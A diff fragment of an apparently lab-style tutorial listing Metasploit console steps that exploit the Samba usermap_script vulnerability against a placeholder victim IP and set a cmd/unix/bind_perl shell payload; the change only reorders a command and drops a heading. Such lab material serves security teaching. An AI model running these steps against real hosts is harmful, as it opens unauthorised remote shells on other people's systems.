@@ -7,13 +7,10 @@ This exploits a vulnerability that runs before the user gets authenticated and a
 
 ## Activity
 
-Samba usermap_script
---------------------
-
+    services -S samba
     search samba
     use exploit/multi/samba/usermap_script
     info
-    services -S samba
     set RHOST LINUX_VICTIM_IP
     show payloads
     set payload cmd/unix/bind_perl
